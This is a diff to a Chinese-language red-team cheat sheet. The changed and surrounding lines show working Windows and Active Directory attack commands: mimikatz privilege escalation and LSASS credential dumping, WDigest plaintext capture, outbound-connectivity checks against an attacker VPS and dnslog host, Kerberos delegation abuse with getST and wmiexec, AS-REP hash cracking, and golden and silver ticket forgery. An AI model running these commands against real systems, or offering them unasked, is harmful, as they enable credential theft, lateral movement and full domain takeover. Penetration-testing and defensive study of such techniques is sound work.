@@ -112,7 +112,7 @@ Get-MpComputerStatus 2>$null | Select RealTimeProtectionEnabled
 ```
 # 管理员/SYSTEM权限，先提权
 mimikatz # privilege::debug
-mimikatz # token:<REDACTED>
+mimikatz # token::elevate
 mimikatz # sekurlsa::logonpasswords          # 抓LSASS中登录凭据(明文+NTLM)
 
 # Win10/2012R2+默认不存明文，开启WDigest后重启/重登可抓明文
@@ -308,7 +308,7 @@ Yasso.exe all -H 10.10.10.1/24
 ### 4.1 连通性判断
 ```bash
 # 分别测试各协议出网(内网边界/防火墙策略)
-ping 8.8.8.8                       # ICMP
+ping 198.51.100.8                       # ICMP
 curl -x http://<vps>:8080 http://example.com   # HTTP(S)代理出网
 nslookup <dnslog>.dnslog.cn <vps_ip>           # DNS出网(仅53)
 nc -vz <vps> 53 ; nc -vz <vps> 443             # TCP端口出网
@@ -617,7 +617,7 @@ hashcat -m 18200 asrep.txt wordlist.txt
 # 委派滥用(约束委派→域管)
 python3 findDelegation.py domain/user:pass
 python3 getST.py -spn cifs/DC.domain domain/user:pass -impersonate administrator -dc-ip <DC>
-python3 wmiexec.py -k -no-pass domain/<EMAIL-REDACTED>
+python3 wmiexec.py -k -no-pass domain/administrator@DC.domain
 # 黄金票据(需要krbtgt hash,伪造任意用户)
 mimikatz "kerberos::golden /user:administrator /domain:xxx /sid:xxx /krbtgt:<hash> /ptt"
 # 白银票据(服务票据伪造,免接触KDC)
